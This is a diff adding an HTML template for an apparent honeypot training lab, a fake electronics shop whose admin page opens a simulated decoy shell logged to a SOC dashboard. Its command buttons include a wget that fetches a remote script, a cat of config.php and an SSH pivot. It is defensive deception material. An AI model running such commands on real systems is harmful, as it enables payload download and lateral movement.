@@ -1,0 +1,146 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>NovaStore — Tech &amp; Electronics</title>
+  <link rel="stylesheet" href="{{ url_for('static', filename='lab.css') }}">
+</head>
+<body>
+  <header class="navbar">
+    <div class="nav-left">
+      <a class="brand" href="#" id="nav-home">Nova<span>Store</span></a>
+      <form id="search-form" class="search-bar">
+        <input id="search-input" type="search" placeholder="Search laptops, audio, monitors… (or probe query)">
+        <button type="submit">Search</button>
+      </form>
+    </div>
+    <div class="nav-right">
+      <span class="cart-pill">Cart (<strong id="cart-count">0</strong>)</span>
+      <button class="btn btn-primary" id="btn-open-login">Sign In</button>
+      <button class="btn btn-outline hidden" id="btn-sign-out">Sign Out</button>
+      <a class="btn btn-soc" href="{{ soc_url }}" target="_blank" rel="noopener" title="Open Blue-Team SOC Dashboard">SOC &#x2197;</a>
+    </div>
+  </header>
+
+  <!-- Stage 1: Storefront -->
+  <main id="view-store" class="container">
+    <section class="hero">
+      <div>
+        <span class="eyebrow">Featured Collection 2026</span>
+        <h1>Upgrade your desk with NovaStore.</h1>
+        <p>Minimalist hardware, studio audio, and high-refresh displays built for creators and engineers.</p>
+      </div>
+      <div class="hero-note">
+        <strong>New Arrivals:</strong>
+        <p style="margin:6px 0 0;color:#e2e8f0;line-height:1.5">Free shipping on orders over $199. Use search or sign in to manage orders and inventory.</p>
+      </div>
+    </section>
+
+    <section id="product-grid" class="grid">
+      {% for p in products %}
+      <article class="card">
+        <div class="prod-art art-{{ p.id }}">
+          {% if p.id == 1 %}
+          <svg viewBox="0 0 120 80" width="110" height="72"><rect x="18" y="10" width="84" height="52" rx="5" fill="#1e293b" stroke="#60a5fa" stroke-width="2"/><rect x="24" y="16" width="72" height="40" rx="2" fill="#0f172a"/><path d="M8 66h104l-6 6H14z" fill="#334155"/></svg>
+          {% elif p.id == 2 %}
+          <svg viewBox="0 0 120 80" width="110" height="72"><path d="M30 48a30 30 0 0 1 60 0" fill="none" stroke="#c084fc" stroke-width="7" stroke-linecap="round"/><rect x="22" y="42" width="16" height="26" rx="7" fill="#581c87"/><rect x="82" y="42" width="16" height="26" rx="7" fill="#581c87"/></svg>
+          {% elif p.id == 3 %}
+          <svg viewBox="0 0 120 80" width="110" height="72"><rect x="50" y="4" width="20" height="16" rx="3" fill="#475569"/><rect x="50" y="60" width="20" height="16" rx="3" fill="#475569"/><rect x="38" y="16" width="44" height="48" rx="12" fill="#0f172a" stroke="#34d399" stroke-width="3"/><text x="60" y="45" text-anchor="middle" fill="#34d399" font-size="13" font-family="monospace">10:42</text></svg>
+          {% elif p.id == 4 %}
+          <svg viewBox="0 0 120 80" width="110" height="72"><rect x="10" y="22" width="100" height="38" rx="6" fill="#1e293b" stroke="#fbbf24" stroke-width="2"/><g fill="#475569"><rect x="18" y="30" width="10" height="8" rx="2"/><rect x="32" y="30" width="10" height="8" rx="2"/><rect x="46" y="30" width="10" height="8" rx="2"/><rect x="60" y="30" width="10" height="8" rx="2"/><rect x="74" y="30" width="10" height="8" rx="2"/><rect x="88" y="30" width="14" height="8" rx="2"/><rect x="28" y="44" width="64" height="8" rx="2"/></g></svg>
+          {% elif p.id == 5 %}
+          <svg viewBox="0 0 120 80" width="110" height="72"><rect x="14" y="8" width="92" height="52" rx="4" fill="#0f172a" stroke="#38bdf8" stroke-width="2.5"/><rect x="52" y="60" width="16" height="8" fill="#475569"/><rect x="38" y="68" width="44" height="5" rx="2" fill="#334155"/></svg>
+          {% else %}
+          <svg viewBox="0 0 120 80" width="110" height="72"><rect x="24" y="22" width="72" height="36" rx="5" fill="#1e293b" stroke="#fb7185" stroke-width="2"/><rect x="32" y="32" width="22" height="16" rx="2" fill="#334155"/><rect x="62" y="32" width="24" height="16" rx="2" fill="#0f172a"/><circle cx="90" cy="40" r="3" fill="#34d399"/></svg>
+          {% endif %}
+        </div>
+        <span class="tag">{{ p.tag }}</span>
+        <div class="cat">{{ p.category }}</div>
+        <h3>{{ p.name }}</h3>
+        <div class="card-foot">
+          <div>
+            <strong class="price">${{ p.price }}</strong>
+            <span class="rating">&#9733; {{ p.rating }}</span>
+          </div>
+          <button class="btn btn-outline add-cart" data-name="{{ p.name }}">Add to Cart</button>
+        </div>
+      </article>
+      {% endfor %}
+    </section>
+  </main>
+
+  <!-- Stage 3: Admin Panel -->
+  <main id="view-admin" class="container hidden">
+    <div class="admin-head">
+      <div>
+        <h2>NovaStore Admin Console</h2>
+        <p class="muted">Signed in as <strong id="admin-user">admin</strong> · Session <code id="admin-sid"></code></p>
+      </div>
+      <button class="btn btn-outline" id="btn-back-store">&larr; Back to Store</button>
+    </div>
+
+    <div class="admin-grid">
+      <div class="panel">
+        <h3>Recent Orders</h3>
+        <div class="row-item"><span>#NV-4012 · AeroBook Pro 14</span><strong>$1,299</strong></div>
+        <div class="row-item"><span>#NV-4011 · Pulse ANC Headphones</span><strong>$249</strong></div>
+        <div class="row-item"><span>#NV-4010 · CloudDrive NVMe 2TB</span><strong>$169</strong></div>
+      </div>
+      <div class="panel">
+        <h3>Store Users</h3>
+        <div class="row-item"><span>admin@novastore.local</span><span class="muted">Administrator</span></div>
+        <div class="row-item"><span>ops@novastore.local</span><span class="muted">Operations</span></div>
+        <div class="row-item"><span>support@novastore.local</span><span class="muted">Support</span></div>
+      </div>
+      <div class="panel">
+        <h3>Server Health</h3>
+        <p class="muted">Inspect app status, config files, and logs via the internal maintenance console.</p>
+        <button class="btn btn-primary" id="btn-trigger-diag">Open Maintenance Console</button>
+      </div>
+    </div>
+
+    <!-- Stage 4: Sandboxed In-Browser Decoy Shell -->
+    <section id="shell-section" class="shell-box hidden">
+      <div class="shell-head">
+        <span>&#x1F534; Simulated Decoy Shell — <code>www-data@novastore-web-01:/var/www/novastore$</code> (In-Memory Only)</span>
+        <span id="shell-mitre" class="shell-mitre">Logged to SOC Replay</span>
+      </div>
+      <div class="chips">
+        <button class="chip" data-cmd="whoami">whoami</button>
+        <button class="chip" data-cmd="ls">ls</button>
+        <button class="chip" data-cmd="cat notes.txt">cat notes.txt</button>
+        <button class="chip" data-cmd="cat config.php">cat config.php</button>
+        <button class="chip" data-cmd="uname -a">uname -a</button>
+        <button class="chip" data-cmd="ifconfig">ifconfig</button>
+        <button class="chip" data-cmd="wget http://demo-lab.xyz/a.sh">wget …</button>
+        <button class="chip" data-cmd="ssh admin@10.20.1.55">ssh pivot …</button>
+      </div>
+      <div id="shell-output" class="terminal">Connected to decoy session (no real reverse shell or OS access).
+Type a command or click a chip above. Try: help</div>
+      <form id="shell-form" class="shell-input">
+        <span class="prompt">www-data@novastore-web-01:~$</span>
+        <input id="shell-cmd" type="text" placeholder="Type decoy command (ls, cat notes.txt, whoami…)" autocomplete="off">
+        <button type="submit" class="btn btn-danger">Run</button>
+      </form>
+    </section>
+  </main>
+
+  <!-- Stage 2: Login Modal -->
+  <div id="login-modal" class="modal hidden">
+    <div class="modal-card">
+      <button class="modal-close" id="btn-close-login">&times;</button>
+      <h2>Sign In to NovaStore</h2>
+      <p class="muted">Enter your administrator credentials to access the store console.</p>
+      <form id="login-form">
+        <label>Username / Email<input id="login-user" type="text" placeholder="admin@novastore.local" required></label>
+        <label>Password<input id="login-pass" type="password" placeholder="Enter password" required></label>
+        <div id="login-err" class="muted" style="color:#dc2626;display:none"></div>
+        <button type="submit" class="btn btn-primary w-full">Sign In</button>
+      </form>
+    </div>
+  </div>
+
+  <script src="{{ url_for('static', filename='lab.js') }}"></script>
+</body>
+</html>
